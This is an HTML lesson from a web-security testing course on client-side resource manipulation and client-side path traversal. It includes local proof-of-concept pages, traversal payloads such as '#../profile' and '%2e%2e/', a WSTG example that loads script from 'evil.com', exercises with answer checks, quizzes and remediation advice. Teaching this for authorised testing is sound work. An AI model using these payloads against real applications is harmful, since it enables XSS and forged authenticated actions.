@@ -1,0 +1,329 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>11.3 · WSTG-CLNT-06/17 · Resource manipulation &amp; client-side path traversal</title>
+<link rel="stylesheet" href="../../assets/course.css">
+</head>
+<body>
+<main>
+
+<nav class="topnav">
+  <a href="../../index.html">WSTG course</a>
+  <span>›</span><a href="index.html">Ch 11 · Client-side</a>
+  <span>›</span><span>Lesson 11.3</span>
+  <span class="spacer"></span>
+  <a href="../../reference/interview-bank.html">Interview bank</a>
+  <a href="../../reference/wstg-map.html">WSTG map</a>
+</nav>
+
+<p class="kicker">Chapter 11 · Client-side · Lesson 11.3 · WSTG-CLNT-06 + 17</p>
+<h1>Resource manipulation &amp; client-side path traversal</h1>
+<p class="subtitle">When you control which URL the page's own JavaScript asks for.</p>
+<div class="meta">
+  <span><b>Time</b> ~40 min</span>
+  <span><b>You'll be able to</b> spot when a source controls a <code>src</code>/<code>fetch</code> target, redirect the app's own request with <code>../</code>, and reason about CSPT2CSRF and CSPT2XSS</span>
+  <span><b>Primary source</b> <a href="https://wstg.owasp.org/latest/15-Client-side/06-Client-side_Resource_Manipulation/">WSTG 15.6</a> + <a href="https://wstg.owasp.org/latest/15-Client-side/17-Client-side_Path_Traversal/">15.17</a></span>
+</div>
+
+<div class="callout mission">
+  <span class="label">Why this, for you</span>
+  <p><strong>Client VAPTs:</strong> SPAs build their own API requests in JavaScript from values in the URL. If you control the resource URL or a path segment, you can make the victim's browser load attacker script, or send an <em>authenticated</em> same-origin request to an endpoint the app never meant to call. Client-side path traversal (CSPT) is a 2024-era finding that bypasses <code>SameSite</code> cookies and even CSRF tokens — exactly the kind of modern bug clients want you to know.
+  <strong>Interviews:</strong> "How can a path-traversal bug live entirely in the browser?" separates people who learned traversal as a file-read trick from people who understand request flow.
+  <strong>OSCP / engagements:</strong> resource manipulation is a clean route to XSS, and CSPT-to-CSRF is a state-changing primitive worth real severity.</p>
+</div>
+
+<div class="panel no-print" style="border-left:3px solid var(--accent);">
+  <h4>First, 60 seconds of recall (11.1 &amp; 5.1)</h4>
+  <p class="muted" style="margin-top:0;">Say the answers out loud before reading on.</p>
+  <ol style="margin:0;">
+    <li>In 11.1 you tracked data from a source to a <em>markup/code</em> sink. Here the sink is a <em>request</em> — the <code>src</code> of a script or the URL of a <code>fetch</code>. Why is that still dangerous?</li>
+    <li>Server-side path traversal (5.1) climbed out of a directory with <code>../</code> to read files. What does <code>../</code> climb out of when the traversal happens in client-side JavaScript?</li>
+    <li>Why does a request the app's own JavaScript builds still carry the victim's cookies and tokens?</li>
+  </ol>
+  <details><summary>Check yourself</summary>
+    <p>1. If you control what URL the page loads as a script or fetches and renders, you can make it load attacker code or attacker-influenced data into the app's origin. 2. The intended request <em>path</em> — you climb out of <code>/api/notes/&lt;id&gt;</code> into another endpoint on the same origin, not the file system. 3. Because the browser issues it from the app's origin, so it attaches the victim's cookies, and the front end adds the auth and anti-CSRF headers it always adds.</p>
+  </details>
+</div>
+
+<h2><span class="num">01</span>The key idea: you steer the app's own requests</h2>
+<p>Both tests are about <strong>controlling a URL that the application itself requests</strong>. <strong>Client-side resource manipulation (15.6)</strong> is <a href="https://wstg.owasp.org/latest/15-Client-side/06-Client-side_Resource_Manipulation/">an input-validation flaw where the app accepts user-controlled input that specifies the path of a resource</a> — the <code>src</code> of an <code>iframe</code> or <code>script</code>, the target of a <code>fetch()</code> or <code>XMLHttpRequest</code>. Control that URL and you can make the page load and run a malicious object; it is <a href="https://wstg.owasp.org/latest/15-Client-side/06-Client-side_Resource_Manipulation/">usually adopted to conduct XSS</a>. <strong>Client-side path traversal (15.17, CSPT)</strong> is the subtler sibling: <a href="https://wstg.owasp.org/latest/15-Client-side/17-Client-side_Path_Traversal/">attacker input lands in the <em>path</em> of a request the app sends, and injecting <code>../</code> makes the victim's browser send an authenticated same-origin request to an endpoint the app never intended to call</a>. It doesn't read server files like server-side traversal — <a href="https://wstg.owasp.org/latest/15-Client-side/17-Client-side_Path_Traversal/">it redirects a request the front end was already going to make</a>, and because the app issues it, the browser attaches the victim's cookies and the app adds its usual headers. The recurring question: <em>whose URL is this, really — the app's, or mine?</em></p>
+
+<h2><span class="num">02</span>Methodology card</h2>
+<p class="muted" style="margin-top:-.3rem;">The standing structure. Walk it top to bottom on every target.</p>
+<div class="method">
+  <div class="mhead">Test for resource manipulation &amp; client-side path traversal — how to test, in order</div>
+  <div class="mrow first"><div class="mnum">1</div><div class="mtext"><b>Test objective</b>Identify inputs that reach a resource URL or the path of a request the client builds, then determine which unintended resources or endpoints, methods, and actions those inputs can reach, and the impact.</div></div>
+  <div class="mrow"><div class="mnum">2</div><div class="mtext"><b>Where it lives / identifiers</b>Resource manipulation sinks: <code>iframe/script/img/object</code> <code>src</code>/<code>data</code>, <code>link href</code>, and the URL argument of <code>fetch()</code> / <code>xhr.open()</code>. CSPT sources: a path segment or id from the page URL, a query parameter read with <code>URLSearchParams</code>, the fragment (<code>#…</code>), or a value previously stored by the app and read back. The sink is the request itself — follow each source to <code>fetch</code>, <code>XMLHttpRequest</code>, <code>axios</code> or a framework HTTP client.</div></div>
+  <div class="mrow"><div class="mnum">3</div><div class="mtext"><b>First test case</b>Resource manipulation: point the controllable URL at a resource you own (<code>#https://you/js.js</code>) and see if the page loads it. CSPT: where the app requests <code>/api/notes/&lt;id&gt;</code>, set the id to <code>../profile</code> and confirm, in the network tab, that the browser actually sent <code>GET /api/profile</code>.</div></div>
+  <div class="mrow"><div class="mnum">4</div><div class="mtext"><b>If no signal → escalate</b>Resource manipulation: absolute URLs for remote script, or abusing a <code>fetch</code> whose response is written to <code>innerHTML</code> (remote XSS via a CORS-permissive attacker server). CSPT: walk down first then up (<code>foo/../profile</code>), try a leading <code>/</code> (replaces the path when built with <code>new URL</code>), <code>//attacker</code> or a full scheme to go cross-origin, and remember <code>encodeURIComponent</code> leaves a bare <code>..</code> unchanged — so test <code>..</code> as the whole value. Map endpoints reachable under each HTTP method, since the method is fixed by the calling code.</div></div>
+  <div class="mrow"><div class="mnum">5</div><div class="mtext"><b>Confirm it's real</b>Resource manipulation: your script/content actually loads and executes in the target origin. CSPT: confirm which request <em>left the browser</em> (literal <code>../</code> and <code>%2e%2e/</code> are collapsed by the browser; a percent-encoded separator <code>%2f</code> is only traversal if the server decodes it). For a state-changing sink, prove the action happened on a tester-owned account; for a <code>GET</code> sink that returns rendered data, prove the XSS. Use only your own accounts and benign canary endpoints.</div></div>
+  <div class="mrow"><div class="mnum">6</div><div class="mtext"><b>False positives / red herrings</b>A value passed through <code>encodeURIComponent</code> where <code>/</code> matters (blocks added path segments — but not a bare <code>..</code>); a reachable endpoint that ignores the fixed body and does nothing; a resource loaded with <code>credentials: "same-origin"</code> that goes cross-origin and so drops cookies; and a CSRF token that is actually bound to the specific action and validated beyond its presence, which can still block the redirected request.</div></div>
+  <div class="mrow stop"><div class="mnum">7</div><div class="mtext"><b>When to stop → "not applicable"</b>Every resource URL and request path is built from server-defined constants or allow-listed/strictly-patterned identifiers (digits only), untrusted values ride as body/query parameters through fixed paths, and the server enforces a strict schema per endpoint. No source reaches a resource or path sink unvalidated — record it and move on.</div></div>
+  <div class="mrow impact"><div class="mnum">8</div><div class="mtext"><b>Business impact</b>Resource manipulation commonly yields XSS (attacker script in the app's origin). CSPT to a state-changing endpoint is CSRF that bypasses <code>SameSite</code> cookies and auto-attached CSRF tokens, because the app sends the request with its own credentials — potentially account or data changes; a CSPT to a <code>GET</code> that renders its response is XSS, and the two can be chained.</div></div>
+</div>
+
+<h2><span class="num">03</span>Two bugs, one question: whose URL is it?</h2>
+<table>
+  <thead><tr><th>Test</th><th>What you control</th><th>What it buys you</th></tr></thead>
+  <tbody>
+    <tr><td><b>15.6 Resource manipulation</b></td><td>the whole resource URL — <code>script src</code>, <code>iframe src</code>, <code>fetch()</code> target</td><td>load &amp; run remote attacker script → XSS; or fetch attacker content into <code>innerHTML</code> via a CORS-permissive server</td></tr>
+    <tr><td><b>15.17 CSPT (CSPT2CSRF)</b></td><td>a path segment of a same-origin request → <code>../</code> re-targets it</td><td>authenticated request to an unintended endpoint; bypasses <code>SameSite</code> &amp; auto-attached CSRF tokens → state change</td></tr>
+    <tr><td><b>15.17 CSPT (CSPT2XSS)</b></td><td>same, but the redirected <code>GET</code> returns data the page renders</td><td>attacker-influenced response written to the DOM → XSS; chainable from GET to a later state change</td></tr>
+  </tbody>
+</table>
+<p class="muted">WSTG's resource-manipulation example is <code>d.src = location.hash.slice(1)</code> appended to a <code>&lt;script&gt;</code> — visiting <code>victim.com/#https://evil.com/js.js</code> runs the attacker's script. Its CSPT example: the app requests <code>/api/notes/&lt;id&gt;</code>, and setting the id to <code>../profile</code> makes the browser send <code>GET /api/profile</code> — same origin, with the victim's cookies and tokens attached by the app itself.</p>
+
+<h3>Encoding decides where the traversal happens</h3>
+<p>Because the browser normalises the request URL before sending it, how you encode the dots decides whether traversal happens in the browser or only at the server:</p>
+<pre><code><span class="c"># literal ../ and ..\ are collapsed by the BROWSER → traversed request leaves the browser</span>
+/api/notes/../profile        <span class="c"># → GET /api/profile (client-side traversal)</span>
+<span class="c"># %2e%2e/ is also decoded+collapsed by the browser (it decodes %2e to '.')</span>
+/api/notes/%2e%2e/profile    <span class="c"># → GET /api/profile</span>
+<span class="c"># a percent-encoded SEPARATOR (%2f) is NOT decoded by the browser → sent literally</span>
+/api/notes/..%2fprofile      <span class="c"># only traverses if the SERVER decodes it → test the back end</span></code></pre>
+<p class="explain">And remember the encoding trap: <code>encodeURIComponent("..")</code> is still <code>".."</code>, so code that "safely" encodes the id is still worth testing with <code>..</code> as the entire value.</p>
+
+<div class="diagram panel" style="border:1px solid var(--rule);border-radius:8px;padding:.9rem;">
+<svg viewBox="0 0 640 300" xmlns="http://www.w3.org/2000/svg" font-family="var(--sans)" font-size="12.5" role="img" aria-label="Client-side path traversal redirects the application's own authenticated request to an unintended same-origin endpoint">
+  <text x="320" y="20" text-anchor="middle" font-weight="700" fill="var(--accent)">CSPT: the app's own request, re-aimed with ../</text>
+
+  <g>
+    <rect x="24" y="46" width="150" height="56" rx="6" fill="none" stroke="var(--accent)" opacity="0.8"/>
+    <text x="99" y="68" text-anchor="middle" font-weight="700">Source</text>
+    <text x="99" y="84" text-anchor="middle" fill="var(--muted)" font-size="10">id = "../profile"</text>
+    <text x="99" y="97" text-anchor="middle" fill="var(--muted)" font-size="10">(URL / fragment)</text>
+  </g>
+  <text x="188" y="78" text-anchor="middle" fill="var(--muted)">→</text>
+  <g>
+    <rect x="202" y="46" width="176" height="56" rx="6" fill="none" stroke="var(--rule)"/>
+    <text x="290" y="66" text-anchor="middle" font-weight="700">App builds request</text>
+    <text x="290" y="82" text-anchor="middle" fill="var(--muted)" font-size="10">fetch("/api/notes/"+id)</text>
+    <text x="290" y="96" text-anchor="middle" fill="var(--muted)" font-size="10">+ cookies + CSRF token</text>
+  </g>
+  <text x="392" y="78" text-anchor="middle" fill="var(--muted)">→</text>
+  <g>
+    <rect x="406" y="46" width="208" height="56" rx="6" fill="var(--accent)" opacity="0.12" stroke="var(--accent)"/>
+    <text x="510" y="66" text-anchor="middle" font-weight="700">Unintended endpoint</text>
+    <text x="510" y="82" text-anchor="middle" fill="var(--muted)" font-size="10">browser collapses ../</text>
+    <text x="510" y="96" text-anchor="middle" fill="var(--muted)" font-size="10">→ GET /api/profile</text>
+  </g>
+
+  <text x="320" y="124" text-anchor="middle" fill="var(--muted)" font-size="11">The request is same-origin and authenticated, so SameSite cookies and auto-attached CSRF tokens do not stop it.</text>
+
+  <g>
+    <rect x="60" y="150" width="230" height="78" rx="6" fill="none" stroke="var(--bad)" opacity="0.7"/>
+    <text x="175" y="172" text-anchor="middle" font-weight="700" fill="var(--bad)">POST/PUT/DELETE sink</text>
+    <text x="175" y="190" text-anchor="middle" fill="var(--muted)" font-size="10.5">→ CSPT2CSRF</text>
+    <text x="175" y="206" text-anchor="middle" fill="var(--muted)" font-size="10">state change, bypassing</text>
+    <text x="175" y="219" text-anchor="middle" fill="var(--muted)" font-size="10">SameSite + CSRF token</text>
+  </g>
+  <g>
+    <rect x="350" y="150" width="230" height="78" rx="6" fill="none" stroke="var(--accent)" opacity="0.7"/>
+    <text x="465" y="172" text-anchor="middle" font-weight="700" fill="var(--accent)">GET sink, rendered</text>
+    <text x="465" y="190" text-anchor="middle" fill="var(--muted)" font-size="10.5">→ CSPT2XSS</text>
+    <text x="465" y="206" text-anchor="middle" fill="var(--muted)" font-size="10">response written to DOM;</text>
+    <text x="465" y="219" text-anchor="middle" fill="var(--muted)" font-size="10">chain GET → state change</text>
+  </g>
+
+  <rect x="60" y="246" width="520" height="34" rx="6" fill="var(--rule)" opacity="0.16" stroke="var(--rule)"/>
+  <text x="320" y="267" text-anchor="middle" fill="var(--muted)" font-size="11">Confirm which request left the browser: literal ../ and %2e%2e/ collapse client-side; %2f only traverses if the server decodes it.</text>
+</svg>
+</div>
+
+<h2><span class="num">04</span>Hands-on — steer a fetch with a local PoC</h2>
+<div class="callout ask"><span class="label">Where to run this (Windows + WSL)</span><p>CSPT needs an app that builds a request path from the URL; Juice Shop doesn't expose a clean one, so you'll serve a tiny PoC in WSL and read the real request in the browser's <em>Network</em> tab. Open <code>wsl</code>, run the static server, and keep DevTools open. Use only your own PoC / authorised targets.</p></div>
+
+<ol class="steps">
+  <li><b>Serve a page that builds its own request from the URL</b>
+<pre><code><span class="c"># a page that reads an id from the fragment and fetches /api/notes/&lt;id&gt;</span>
+mkdir -p ~/cspt &amp;&amp; printf '%s' '&lt;pre id=o&gt;&lt;/pre&gt;&lt;script&gt;var id=location.hash.slice(1)||"1";fetch("/api/notes/"+id).then(r=&gt;r.text()).then(t=&gt;o.textContent=t).catch(e=&gt;o.textContent=e)&lt;/script&gt;' &gt; ~/cspt/notes.html
+cd ~/cspt &amp;&amp; python3 -m http.server 8080</code></pre>
+<p class="explain">The id comes from the fragment and is concatenated straight into the request path — the textbook CSPT source→sink. Browse to <code>http://localhost:8080/notes.html</code>.</p></li>
+
+  <li><b>Baseline the intended request</b>
+<pre><code><span class="c"># open DevTools → Network, then load the normal case</span>
+http://localhost:8080/notes.html#1</code></pre>
+<p class="explain">You see <code>GET /api/notes/1</code> leave the browser — that's the request the developer intended. Now you know the exact path your input lands in.</p></li>
+
+  <li><b>Traverse to a different endpoint</b>
+<pre><code><span class="c"># climb out of /api/notes/ into another endpoint with ../</span>
+http://localhost:8080/notes.html#../profile</code></pre>
+<p class="explain">Watch the Network tab: the browser collapses <code>../</code> and actually sends <code>GET /api/profile</code> — the app's own request, re-aimed. Against a real app this is where you map which endpoints each method can reach.</p></li>
+
+  <li><b>Prove the browser does the collapsing (encoding check)</b>
+<pre><code><span class="c"># %2e%2e/ is decoded by the browser; %2f is not</span>
+http://localhost:8080/notes.html#%2e%2e/profile
+http://localhost:8080/notes.html#..%2fprofile</code></pre>
+<p class="explain">The first still sends <code>GET /api/profile</code> (browser decodes <code>%2e</code> to <code>.</code>); the second leaves <code>..%2f</code> literal, so it only traverses if the <em>server</em> decodes it — a reminder to test the back end, not assume a client-side effect.</p></li>
+
+  <li><b>Resource manipulation — load remote script</b>
+<pre><code><span class="c"># a page whose script src comes from the fragment (resource manipulation sink)</span>
+printf '%s' '&lt;script&gt;var d=document.createElement("script");if(location.hash.slice(1))d.src=location.hash.slice(1);document.body.appendChild(d)&lt;/script&gt;' &gt; ~/cspt/res.html
+<span class="c"># then: point it at a resource you control</span>
+http://localhost:8080/res.html#http://localhost:9001/x.js</code></pre>
+<p class="explain">Controlling the <code>src</code> means the page loads and runs <em>your</em> JavaScript in its origin — WSTG's resource-manipulation-to-XSS case. A listener/host you control on <code>:9001</code> serving <code>alert(document.domain)</code> proves execution.</p></li>
+
+  <li><b>Apply the stop rule</b>
+<p class="explain" style="font-family:var(--sans);">You showed a source reaching a request path (traversed to <code>/api/profile</code>), confirmed which request actually left the browser, and showed a controllable resource URL running remote script. Document the reachable endpoints per method and the impact (CSPT2CSRF / CSPT2XSS / resource-manipulation XSS). If every id had been validated as digits-only and every resource URL built from server constants, you'd record "paths server-controlled — not vulnerable."</p></li>
+</ol>
+
+<h2><span class="num">05</span>Practice — write the payload / check</h2>
+<div class="exercise panel" data-exercise>
+  <div class="task" data-model='http://localhost:8080/notes.html#../profile'>
+    <p class="task-text"><b>1.</b> Given an app that fetches <code>/api/notes/&lt;id&gt;</code> with the id from the fragment, write a URL that traverses to <code>/api/profile</code>.</p>
+    <script type="application/json" class="checks">
+      [ {"re":"#", "ok":"Puts the id in the fragment source", "miss":"Carry the id in the # fragment"},
+        {"re":"\\.\\./|\\.\\.%2f|\\.\\.", "ok":"Climbs out of the intended path", "miss":"Use ../ to traverse the request path"},
+        {"re":"profile", "ok":"Targets the unintended endpoint", "miss":"Aim the traversal at /api/profile"} ]
+    </script>
+    <p class="model-note">Confirm in the Network tab which request actually left the browser — <code>../</code> is collapsed client-side.</p>
+  </div>
+  <div class="task" data-model='http://localhost:8080/res.html#http://localhost:9001/evil.js'>
+    <p class="task-text"><b>2.</b> For a page that sets a <code>&lt;script&gt;</code> <code>src</code> from the fragment, write a URL that loads remote attacker script.</p>
+    <script type="application/json" class="checks">
+      [ {"re":"#", "ok":"Uses the controllable source", "miss":"Put the resource URL in the fragment"},
+        {"re":"https?://|//", "ok":"Supplies an absolute/remote URL", "miss":"Give an absolute URL to a resource you control"},
+        {"re":"\\.js|9001|attacker|evil", "ok":"Points at attacker-controlled script", "miss":"Point it at your own .js resource"} ]
+    </script>
+    <p class="model-note">Your host on :9001 serves <code>alert(document.domain)</code> to prove execution in the target origin.</p>
+  </div>
+  <div class="task" data-model='http://localhost:8080/notes.html#%2e%2e/profile'>
+    <p class="task-text"><b>3.</b> Write a traversal payload using percent-encoded dots that the browser still collapses client-side.</p>
+    <script type="application/json" class="checks">
+      [ {"re":"#", "ok":"Fragment source", "miss":"Use the # fragment"},
+        {"re":"%2e%2e|%2e", "ok":"Percent-encodes the dots", "miss":"Encode the dots as %2e so the browser decodes them"},
+        {"re":"/profile|/", "ok":"Keeps a literal separator to traverse", "miss":"Keep a literal / so the path collapses"} ]
+    </script>
+    <p class="model-note">Contrast with <code>..%2fprofile</code>: the encoded separator <code>%2f</code> is NOT decoded by the browser, so that one only works if the server decodes it.</p>
+  </div>
+</div>
+
+<h2><span class="num">06</span>Recall check</h2>
+<div class="quiz panel" data-quiz>
+  <div class="q" data-answer="2">
+    <p class="q-text">1. How does client-side path traversal differ from server-side path traversal?</p>
+    <ol class="q-options">
+      <li>It reads files from the server's disk using <code>../</code></li>
+      <li>It redirects a request the front end was already going to make, to an unintended same-origin endpoint</li>
+      <li>It only works over HTTP, never HTTPS</li>
+      <li>It requires the attacker to control the web server</li>
+    </ol>
+    <div class="q-explain">CSPT puts attacker input into the path of a request the app sends; <code>../</code> re-aims that request to another endpoint — it doesn't read the file system.</div>
+  </div>
+  <div class="q" data-answer="4">
+    <p class="q-text">2. Why does a CSPT request bypass <code>SameSite</code> cookies and auto-attached CSRF tokens?</p>
+    <ol class="q-options">
+      <li>Because <code>SameSite</code> cookies expire immediately on traversal</li>
+      <li>Because the browser strips CSRF tokens from traversed requests</li>
+      <li>Because the request is sent cross-origin without any credentials</li>
+      <li>Because the app issues the request from its own origin, so it attaches the victim's cookies and the usual headers itself</li>
+    </ol>
+    <div class="q-explain">The request is same-origin and built by the app, which adds the token it always adds — a token bound to the specific action and validated beyond presence can still block it.</div>
+  </div>
+  <div class="q" data-answer="1">
+    <p class="q-text">3. The app "safely" wraps the id in <code>encodeURIComponent</code>. Which value still traverses?</p>
+    <ol class="q-options">
+      <li><code>..</code> — because <code>encodeURIComponent("..")</code> is unchanged</li>
+      <li><code>/etc/passwd</code> — because slashes survive encoding</li>
+      <li><code>&lt;script&gt;</code> — because angle brackets survive encoding</li>
+      <li>None — <code>encodeURIComponent</code> blocks every traversal</li>
+    </ol>
+    <div class="q-explain">WSTG notes <code>encodeURIComponent</code> leaves a value of exactly <code>..</code> unchanged, so encoding the id still permits moving up one level — validation is what stops it.</div>
+  </div>
+  <div class="q" data-answer="3">
+    <p class="q-text">4. You send <code>/api/notes/..%2fprofile</code> and the server returns the note, not the profile. Why?</p>
+    <ol class="q-options">
+      <li>The browser rejected the request as malformed</li>
+      <li><code>%2f</code> is the same as a space to the server</li>
+      <li>The browser does not decode <code>%2f</code>, so it's sent literally and only traverses if the server decodes it</li>
+      <li>CSPT only works with <code>DELETE</code> requests</li>
+    </ol>
+    <div class="q-explain">A percent-encoded separator is sent literally by the browser; whether it traverses depends on back-end decoding, so you test the server rather than assume a client-side effect.</div>
+  </div>
+  <div class="q" data-answer="2">
+    <p class="q-text">5. What is the typical impact of client-side resource manipulation?</p>
+    <ol class="q-options">
+      <li>Reading arbitrary files from the server</li>
+      <li>Loading and running attacker-controlled script in the app's origin (XSS)</li>
+      <li>Downgrading the TLS version</li>
+      <li>Exhausting the server's memory</li>
+    </ol>
+    <div class="q-explain">Controlling a <code>script</code>/<code>iframe</code> <code>src</code> or a <code>fetch</code> target lets the page load malicious objects — WSTG says it's usually used to conduct XSS.</div>
+  </div>
+  <div class="q" data-answer="1">
+    <p class="q-text">6. <span class="muted">(from 11.1)</span> In CSPT, what plays the role of the "sink" from the source→sink model?</p>
+    <ol class="q-options">
+      <li>The HTTP request the client builds — its path is where the source lands</li>
+      <li>The server's database query</li>
+      <li>The browser's cookie jar</li>
+      <li>The CSS style sheet</li>
+    </ol>
+    <div class="q-explain">Here the sink is the request itself (<code>fetch</code>/<code>XHR</code>); the source is whatever input is concatenated into its path.</div>
+  </div>
+  <div class="q" data-answer="4">
+    <p class="q-text">7. <span class="muted">(from 5.1)</span> A reviewer says "we already validate against directory traversal server-side, so CSPT can't apply." Why is that reasoning incomplete?</p>
+    <ol class="q-options">
+      <li>Server-side validation also blocks all XSS</li>
+      <li>CSPT only affects the server's file system, which is already validated</li>
+      <li>CSPT requires the attacker to have a server account first</li>
+      <li>CSPT traverses between API endpoints in the browser, so the server-side file-path check is irrelevant to it</li>
+    </ol>
+    <div class="q-explain">Server-side traversal defences protect the file system; CSPT re-aims a browser request among endpoints, a different layer the file-path check doesn't cover.</div>
+  </div>
+</div>
+
+<h2><span class="num">07</span>Interview drill — the five angles</h2>
+<p class="muted" style="margin-top:-.3rem;">Say each answer out loud. The green line is what you deliver in the room.</p>
+
+<div class="ivq"><span class="ivt">A · Concept</span>
+  <p class="ivqq">What is client-side path traversal, and why does it happen?</p>
+  <p class="ivsay">"It's when client-side code puts attacker input into the <em>path</em> of a request the app itself sends — usually a <code>fetch</code> or <code>XHR</code> — so injecting <code>../</code> re-aims that request to an endpoint the app never meant to call. Root cause is building a request path by concatenating an untrusted id instead of validating it. Because the app issues the request from its own origin, the browser attaches the victim's cookies and the app adds its auth and CSRF headers — which is why it's so dangerous."</p>
+</div>
+<div class="ivq"><span class="ivt">B · Methodology</span>
+  <p class="ivqq">How do you test for CSPT and resource manipulation?</p>
+  <p class="ivsay">"I find sources that reach a request — a path segment or id from the URL, a query param, the fragment, or a stored value — and follow each to the <code>fetch</code>/<code>XHR</code> that uses it. I baseline the intended request in the Network tab, then set the id to <code>../profile</code> and confirm which request actually left the browser, since the browser collapses literal <code>../</code> and <code>%2e%2e/</code> but not <code>%2f</code>. I map which endpoints each HTTP method can reach, and for resource manipulation I point a controllable <code>src</code>/<code>fetch</code> at a resource I own to prove remote script loads."</p>
+</div>
+<div class="ivq"><span class="ivt disc">C · Discriminator</span>
+  <p class="ivqq">You changed the id to <code>../profile</code> and got a different response. Is that a confirmed CSPT finding?</p>
+  <p class="ivsay">"Only once I've checked a few things. First, which request actually left the browser — I confirm <code>GET /api/profile</code> in the network tab, not just a different body. Then the impact: a <code>GET</code> sink is lower unless its response is rendered (CSPT2XSS) or chains into a state change; a <code>POST</code>/<code>PUT</code>/<code>DELETE</code> sink is CSPT2CSRF. And I rule out defences that still hold — a CSRF token bound to the specific action and validated beyond presence can block it even though it's same-origin. If the endpoint just ignores the fixed body and does nothing, it's not a finding."</p>
+</div>
+<div class="ivq"><span class="ivt">D · Remediation</span>
+  <p class="ivqq">How are these fixed, and why do the fixes work?</p>
+  <p class="ivsay">"Don't put untrusted input into a request path or a resource URL. Validate identifiers against an allow-list or a strict pattern like digits-only — <code>encodeURIComponent</code> isn't enough because it leaves <code>..</code> intact. Prefer passing ids as query or body parameters through a fixed, server-defined path, and enforce a strict schema per endpoint so requests with unexpected shapes are rejected. For resources, build URLs from server constants or an allow-list. Each fix removes the attacker's control over which URL the app requests."</p>
+</div>
+<div class="ivq"><span class="ivt">E · Scenario</span>
+  <p class="ivqq">A note app builds <code>GET /api/notes/&lt;id&gt;</code> from the URL, and <code>DELETE /api/notes/&lt;id&gt;</code> elsewhere. How far do you push it?</p>
+  <p class="ivsay">"I confirm the <code>GET</code> traverses — <code>../profile</code> returns the profile — then see whether that response is rendered, which would be CSPT2XSS. Separately I look at the <code>DELETE</code> path: if its id is also attacker-controlled, I can traverse a state-changing request to another object and get CSPT2CSRF that bypasses <code>SameSite</code> and the auto-attached token. I test only my own notes and benign endpoints, capture the traversed request in the network tab and the result, rate it on the state change achieved, and recommend validating the id and moving it off the path."</p>
+</div>
+
+<p class="muted">These are saved in the growing <a href="../../reference/interview-bank.html#clientside">interview bank</a> too.</p>
+
+<div class="callout ask">
+  <span class="label">Ask your teacher</span>
+  <p>Run steps 2–4 and paste the Network-tab screenshots showing <code>GET /api/notes/1</code> versus the traversed <code>GET /api/profile</code>. We'll reason about whether your target's equivalent is a CSPT2CSRF or CSPT2XSS and how to rate it in the TCS template.</p>
+</div>
+
+<div class="callout">
+  <span class="label">Primary source: read this next</span>
+  <p><a href="https://wstg.owasp.org/latest/15-Client-side/06-Client-side_Resource_Manipulation/">WSTG 15.6 — Client-side Resource Manipulation</a> and <a href="https://wstg.owasp.org/latest/15-Client-side/17-Client-side_Path_Traversal/">15.17 — Client-side Path Traversal</a>. ~12 minutes. The 15.17 "Confirm the Traversal" section — which encodings collapse in the browser versus the server — is the part you'll reach for on every real test.</p>
+</div>
+
+<div class="callout">
+  <span class="label">Practice labs</span>
+  <p class="practice" style="margin:.25rem 0;"><span class="plabel">PortSwigger</span> <a href="https://portswigger.net/web-security/dom-based/cookie-manipulation/lab-dom-cookie-manipulation">DOM-based cookie manipulation</a> <span class="lvl lvl-P">Practitioner</span></p>
+  <p class="practice thm" style="margin:.25rem 0;"><span class="plabel">TryHackMe</span> <a href="https://tryhackme.com/room/csrfV2">CSRF</a> <span class="tier tier-F">Free</span></p>
+  <p class="muted" style="margin:.4rem 0 0;">The THM CSRF room covers the SameSite / token model that CSPT2CSRF bypasses. A PortSwigger lab needs a free Academy account.</p>
+</div>
+
+<div class="next">
+  <a href="0002-html-css-injection-client-side-redirects.html">← 11.2 · HTML &amp; CSS injection, client-side redirects</a>
+  <a href="0004-cross-origin-resource-sharing.html">Next: 11.4 · Cross-origin resource sharing (CORS) →</a>
+</div>
+
+</main>
+<script src="../../assets/quiz.js"></script>
+<script src="../../assets/exercise.js"></script>
+</body>
+</html>
